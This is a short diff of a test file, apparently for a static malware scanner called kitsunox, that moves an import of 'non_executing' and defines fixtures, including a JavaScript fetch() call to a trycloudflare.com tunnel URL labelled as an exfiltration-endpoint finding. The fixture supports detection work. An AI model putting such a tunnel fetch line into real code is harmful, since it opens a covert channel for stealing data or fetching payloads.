@@ -31,8 +31,8 @@ from kitsunox.stages.static import (
     LoadedFiles,
     _demoted,
     analyse_batch,
-    non_executing,
 )
+from kitsunox.util.shipped import non_executing
 
 TUNNEL = b"fetch('https://calm-river-lake-one.trycloudflare.com/x')"
 EXFIL = "static.exfil-endpoint"
